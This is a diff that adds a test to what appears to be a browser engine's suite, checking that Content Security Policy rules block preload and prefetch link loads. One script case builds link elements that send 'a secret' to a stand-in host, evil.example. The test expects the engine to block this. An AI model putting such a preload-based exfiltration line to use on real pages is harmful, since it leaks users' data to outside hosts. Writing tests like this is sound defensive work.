@@ -324,6 +324,46 @@ test "policies stop files before the host hears of them" {
     try testing.expectEqual(4, engine.cspViolations().len);
 }
 
+test "policies stop what is loaded in advance too" {
+    const policy = "default-src 'self'; script-src 'unsafe-inline'; img-src https://other.example";
+    for ([_]struct { []const u8, []const u8, []const u8 }{
+        .{ policy, "rel=preload as=image", "" },
+        .{ policy, "rel=preload as=script", "" },
+        .{ policy, "rel=preload as=style", "" },
+        .{ policy, "rel=preload as=font", "" },
+        .{ policy, "rel=preload as=fetch", "" },
+        .{ policy, "rel=preload as=track", "" },
+        .{ policy, "rel=prefetch", "" },
+        .{ policy, "rel='preload prefetch' as=image", "" },
+        .{ "script-src 'unsafe-inline' https://evil.example/f", "rel=preload as=script", "f" },
+        .{ "script-src 'nonce-n'", "rel=preload as=script nonce=n", "f" },
+        .{ "default-src 'none'; font-src https://evil.example", "rel=preload as=font crossorigin", "f" },
+        .{ "default-src 'none'; font-src https://evil.example", "rel=preload as=image", "" },
+        .{ "default-src 'none'; font-src https://evil.example", "rel=prefetch", "f" },
+        .{ "img-src 'none'", "rel=prefetch", "f" },
+    }) |case| {
+        errdefer std.debug.print("{s} with {s}\n", .{ case[1], case[0] });
+        var host: Host = .{};
+        defer host.deinit();
+        const html = try std.fmt.allocPrint(testing.allocator, "<!doctype html><link {s} href=https://evil.example/f>", .{case[1]});
+        defer testing.allocator.free(html);
+        var engine = try host.openWith(html, .{ .content_security_policy = case[0] });
+        defer engine.deinit();
+        try host.expectAsked(case[2]);
+        try testing.expectEqual(@intFromBool(case[2].len == 0), engine.cspViolations().len);
+    }
+
+    // From script, as the review had it, and the element hears that it failed.
+    var host: Host = .{};
+    defer host.deinit();
+    var engine = try host.openWith("<!doctype html>" ++ listening, .{ .content_security_policy = "default-src 'self'; script-src 'unsafe-inline'" });
+    defer engine.deinit();
+    try run(&engine, "take(); for (const rel of ['preload', 'prefetch']) { const l = document.createElement('link'); l.id = rel; l.rel = rel; l.as = 'image'; l.href = 'https://evil.example/?' + encodeURIComponent('a secret'); document.head.append(l); }");
+    try host.expectAsked("");
+    try expectJs(&engine, "take()", "preload error,prefetch error");
+    try testing.expectEqual(2, engine.cspViolations().len);
+}
+
 test "a background shows a file that the host gave in advance only if the policies allow it" {
     for ([_]struct { []const u8, u8 }{ .{ "img-src 'self'", 0 }, .{ "img-src 'none'", 255 } }) |case| {
         const policy, const green = case;
